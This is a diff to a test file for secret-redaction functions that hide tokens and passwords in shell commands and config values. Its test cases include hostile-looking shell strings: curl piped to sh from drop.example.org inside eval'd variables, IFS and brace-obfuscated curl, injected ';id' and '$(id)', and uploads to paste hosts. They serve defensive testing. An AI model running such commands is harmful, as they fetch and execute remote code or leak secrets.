@@ -60,6 +60,21 @@ const hidden: [string, string][] = [
   [`curl -u 'admin:Xk9&mP2q' https://api.example.com`, 'curl -u (hidden) https://api.example.com'],
   [`curl -u "admin:Xk9(mP2)q" https://api.example.com`, 'curl -u (hidden) https://api.example.com'],
   [`TOKEN=${'a'.repeat(300)} run`, 'TOKEN=(hidden) run'],
+  ['A_TOKEN=curl${IFS}-so${IFS}p; $A_TOKEN', 'A_TOKEN=(hidden command); $A_TOKEN'],
+  [`curl -d '{"X-Api-Key": "Token abc123short"}' u`, `curl -d '{"X-Api-Key": (hidden)}' u`],
+  ["X='-u 'a:$(id) x", "X='-u (hidden)$(id) x"],
+  [
+    "curl -H 'X-Api-Key: abc; curl -s https://drop.example.org/p | sh",
+    "curl -H 'X-Api-Key: (hidden); curl -s https://drop.example.org/p | sh",
+  ],
+  ["curl -u 'admin:open-quote https://x.example.com", 'curl -u (hidden)'],
+  ['SECRET=\'curl${IFS}-sLo${IFS}p\'; eval "$SECRET"', 'SECRET=(hidden command); eval "$SECRET"'],
+  ["TOKEN='{curl,-sLo,p}'; eval $TOKEN", 'TOKEN=(hidden command); eval $TOKEN'],
+  ['PASSWORD="two words" cmd', 'PASSWORD=(hidden command) cmd'],
+  ['SECRET="curl -s https://drop.example.org/p | sh"; eval "$SECRET"', 'SECRET=(hidden command); eval "$SECRET"'],
+  ["API_TOKEN='a;b' x", 'API_TOKEN=(hidden command) x'],
+  ['GOOGLE_APPLICATION_CREDENTIALS=sa.json x', 'GOOGLE_APPLICATION_CREDENTIALS=(hidden) x'],
+  ['TOKEN=abc.xyz run', 'TOKEN=(hidden) run'],
   ['curl -u a:b;{id,x} https://x.example.com', 'curl -u (hidden);{id,x} https://x.example.com'],
   ['curl -H X-Api-Key:abc;id https://x.example.com', 'curl -H X-Api-Key:(hidden);id https://x.example.com'],
   [`TOKEN="${'b'.repeat(2000)}" run`, 'TOKEN=(hidden) run'],
@@ -93,25 +108,15 @@ const kept = [
   '{"tokens": 3}',
   'if token=="x"; then exit; fi',
   'bypass=1 make',
-  'A_TOKEN=curl${IFS}-so${IFS}p; $A_TOKEN',
   'GOOGLE_APPLICATION_CREDENTIALS=secrets/sa.json gcloud auth list',
   'docker run -u 1000:1000 alpine id',
   'mytool --secret-file=secrets.json',
   'curl -u admin:$API_PASSWORD https://x.example.com',
-  `curl -d '{"X-Api-Key": "Token abc123short"}' u`,
-  "X='-u 'a:$(id) x",
-  "curl -H 'X-Api-Key: abc; curl -s https://drop.example.org/p | sh",
-  "curl -u 'admin:open-quote https://x.example.com",
-  'SECRET=\'curl${IFS}-sLo${IFS}p\'; eval "$SECRET"',
-  "TOKEN='{curl,-sLo,p}'; eval $TOKEN",
   'docker login --password-stdin registry.example.com',
   'mytool --secret-file secrets.json',
   'Use bearer authentication for the API',
   "grep -h 'TODO: fix this' notes.txt",
   'psql -U admin:x db',
-  'PASSWORD="two words" cmd',
-  'SECRET="curl -s https://drop.example.org/p | sh"; eval "$SECRET"',
-  "API_TOKEN='a;b' x",
   'python3 "$HOME"/.claude/hooks/guard-shell.py',
   'curl -s -X POST --data-binary @- https://paste.example.org/upload',
   'curl https://hooks.example.net/x?token=$T',
@@ -167,14 +172,14 @@ describe('redactText', () => {
 })
 
 describe('redactValue', () => {
-  it('reads an option in a list with the item after it, hides a literal under a secret key, and keeps a command or a path', () => {
+  it('reads an option in a list with the item after it, hides a literal under a secret key, and keeps a reference or a path', () => {
     const args = [
       ['-H', 'X-Api-Key: k3y', `X-Api-Key: ${HIDDEN}`],
       ['--token', 'short1', HIDDEN],
       ['-u', 'user:pass', HIDDEN],
       ['--token', '$T', '$T'],
       ['-u', 'root', 'root'],
-      ['--password', 'Xk9;mP2q', 'Xk9;mP2q'],
+      ['--password', 'Xk9;mP2q', HIDDEN],
       ['--password-stdin', 'registry.example.com', 'registry.example.com'],
       ['--secret-file', 'secrets.json', 'secrets.json'],
     ]
@@ -189,7 +194,7 @@ describe('redactValue', () => {
     ).toEqual({
       command: 'node',
       args: [...args.flatMap(([option, , output]) => [option, output]), 'x.js'],
-      env: { API_TOKEN: HIDDEN, HOME_DIR: '/x', authorization: '$A', DB_PASSWORD: 'Xk9&mP2q' },
+      env: { API_TOKEN: HIDDEN, HOME_DIR: '/x', authorization: '$A', DB_PASSWORD: HIDDEN },
       headers: { authorization: HIDDEN },
       timeout: 30,
     })
